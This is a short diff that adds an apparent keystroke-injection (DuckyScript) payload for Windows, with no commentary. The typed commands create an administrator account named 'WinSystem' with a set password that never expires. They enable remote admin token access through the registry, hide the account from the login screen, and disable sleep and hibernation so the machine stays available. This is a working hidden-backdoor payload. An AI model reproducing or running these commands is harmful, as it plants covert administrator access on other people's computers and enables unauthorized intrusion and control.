@@ -1,0 +1,6 @@
+STRING net user WinSystem Some-P@ssw0rd /add /fullname:"Windows System" /passwordchg:no && net localgroup administrators WinSystem /add
+STRING wmic useraccount where name='WinSystem' set passwordexpires=false && REG ADD "HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /f /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 && REG ADD "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\SpecialAccounts\UserList" /f /v WinSystem /t REG_DWORD /d 0
+STRING powercfg -h off && powercfg /x -hibernate-timeout-ac 0 && powercfg /x -hibernate-timeout-dc 0
+STRING Powercfg /x -standby-timeout-ac 0 && powercfg /x -standby-timeout-dc 0
+STRING powercfg /x -disk-timeout-ac 0 && powercfg /x -disk-timeout-dc 0
+STRING powercfg /x -monitor-timeout-ac 10 && powercfg /x -monitor-timeout-dc 10
